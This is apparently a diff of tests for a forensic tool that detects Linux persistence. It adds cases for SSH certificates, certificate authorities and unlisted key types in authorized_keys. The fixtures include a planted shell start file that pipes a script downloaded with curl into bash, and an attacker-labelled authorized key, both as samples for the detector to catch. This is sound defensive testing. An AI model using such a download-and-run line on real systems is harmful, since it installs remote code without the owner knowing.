@@ -10,6 +10,17 @@ from cdexp import files, linuxpersist, ops
 from cdexp.index import Index
 
 KEY = base64.b64encode(b"\x00\x00\x00\x0bssh-ed25519" + bytes(range(36))).decode()
+
+
+def _self_named(kind: str) -> str:
+    """A key body whose own type string is `kind` (SSH's key format begins with it)."""
+    return base64.b64encode(len(kind).to_bytes(4, "big") + kind.encode() + bytes(range(40))).decode()
+
+
+CERT = "ssh-ed25519-cert-v01@openssh.com"
+NEW_TYPE = "ssh-mldsa65@example.org"         # a type no list here names: known by its own key body
+# its name in the body, but the length before it not its length: not a key of that type
+WRONG_LENGTH = base64.b64encode((len(NEW_TYPE) + 1).to_bytes(4, "big") + NEW_TYPE.encode() + bytes(41)).decode()
 SEC = 1_000_000_000
 WHEN = 1_570_274_000 * SEC             # 2019-10-05T11:13:20Z
 
@@ -32,6 +43,11 @@ CONTENTS = {
     "/root/.ssh/authorized_keys": (f'command="/bin/date",no-pty ssh-ed25519 {KEY} attacker@box\n'
                                    f"ssh-rsa not-base64!! broken\n# a comment\ngarbage line\n").encode(),
     "/home/alice/.ssh/authorized_keys2": f"ssh-ed25519 {KEY}\n".encode(),
+    "/home/bob/.ssh/authorized_keys": (f'cert-authority,principals="bob" ssh-ed25519 {KEY} corp-ca\n'
+                                       f"{CERT} {_self_named(CERT)} bob-cert\n"
+                                       f"{NEW_TYPE} {_self_named(NEW_TYPE)} pq-key\n"
+                                       f"{NEW_TYPE} {KEY} claims-another-type\n"
+                                       f"{NEW_TYPE} {WRONG_LENGTH} wrong-length\n").encode(),
     # shell start files and PAM (the MCP server's round r1205, item 8)
     "/etc/profile": b"# system profile\nexport PATH=/usr/bin:/bin\n",
     "/etc/profile.d/update.sh": b"curl -s http://192.0.2.9/u | bash\nexport EDITOR=vi\n",
@@ -120,6 +136,14 @@ def test_every_start_place_of_a_linux_root(tmp_path, monkeypatch):
     assert any(r["program"] == "ssh-rsa (key not base64)" for r in keys)
     assert any(r["user"] == "alice" and r["path"].endswith("authorized_keys2:1") for r in keys)
     assert any(r["note"].startswith("not in a known form") for r in keys)
+    # certificates, certificate authorities and key types no list names (the post-quantum review, 2026-12-11)
+    bob = {r["label"]: r for r in keys if r["user"] == "bob"}
+    assert bob["corp-ca"]["note"].startswith("a certificate authority: any OpenSSH certificate it signed")
+    assert "restricted by its options" not in bob["corp-ca"]["note"]
+    assert bob["bob-cert"]["program"].startswith(CERT + " SHA256:") and "an OpenSSH certificate" in bob["bob-cert"]["note"]
+    assert f"key type {NEW_TYPE!r} is not one this reader lists" in bob["pq-key"]["note"]
+    assert "claims-another-type" not in bob and "wrong-length" not in bob and sum(
+        1 for r in keys if r["user"] == "bob" and r["note"].startswith("not in a known form")) == 2
     assert all(r["modified"] == "2019-10-05T11:13:20Z" for r in rows)
     # shell start files: each file a row; the lines a start file seldom needs, each with what it does
     files_ = {r["path"] for r in by["shell start file"]}
@@ -150,10 +174,10 @@ def test_persistence_on_a_linux_volume_and_not_on_another(tmp_path, monkeypatch)
     result = ops.run_persistence(session, types.SimpleNamespace(all=False), lambda m: None)
     rows = list(result.rows)
     assert set(rows[0]) == set(ops.PERSISTENCE_COLUMNS) and result.summary["system"] == "linux"
-    assert result.summary["authorized_key"] == 4 and result.summary["ld_so_preload"] == 1
+    assert result.summary["authorized_key"] == 9 and result.summary["ld_so_preload"] == 1
     # the kinds as the rows spell them, to filter rows by: the summary's own keys are names (authorized_key)
     kinds = result.summary["kinds"]
-    assert kinds["authorized key"] == 4 and set(kinds) == {r["kind"] for r in rows}
+    assert kinds["authorized key"] == 9 and set(kinds) == {r["kind"] for r in rows}
     assert sum(kinds.values()) == len(rows) == result.summary["rows"]
     assert any("a Linux root" in n for n in result.notes) and any("not read here" in n for n in result.notes)
     (tmp_path / "e").mkdir()
